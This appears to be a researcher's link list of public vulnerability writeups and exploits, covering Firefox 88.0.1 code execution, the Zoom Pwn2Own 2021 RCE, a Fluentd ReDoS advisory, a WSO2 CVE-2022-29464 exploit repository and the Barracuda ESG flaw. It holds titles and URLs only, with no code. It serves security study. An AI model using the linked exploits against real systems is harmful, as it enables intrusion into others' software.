-- [Mozilla Firefox 88.0.1 - File Extension Execution of Arbitrary Code Exploit](https://0day.today/exploit/36279?__cf_chl_jschl_tk__=pmd_G6m29yFpEw91HdgyhDqA_fgK9zfS4xJgwU6RmcAM_xI-1635293730-0-gqNtZGzNAhCjcnBszQhl) [“CONTENT-TYPE CONFUSION” – UNSAFE CODE EXECUTION](https://besteffortteam.it/mozilla-firefox-content-type-confusion-unsafe-code-execution/)
-- [Zoom RCE from Pwn2Own 2021](https://sector7.computest.nl/post/2021-08-zoom/)
 - GHSL-2021-102: ReDoS (Regular Expression Denial of Service) in Fluentd - [CVE-2021-41186](https://securitylab.github.com/advisories/GHSL-2021-102-fluent-fluentd/)
 - WSO2 RCE exploit and writeup: [CVE-2022-29464](https://github.com/hakivvi/CVE-2022-29464)
 - [Barracuda Email Security Gateway Appliance (ESG) Vulnerability](https://www.barracuda.com/company/legal/esg-vulnerability)
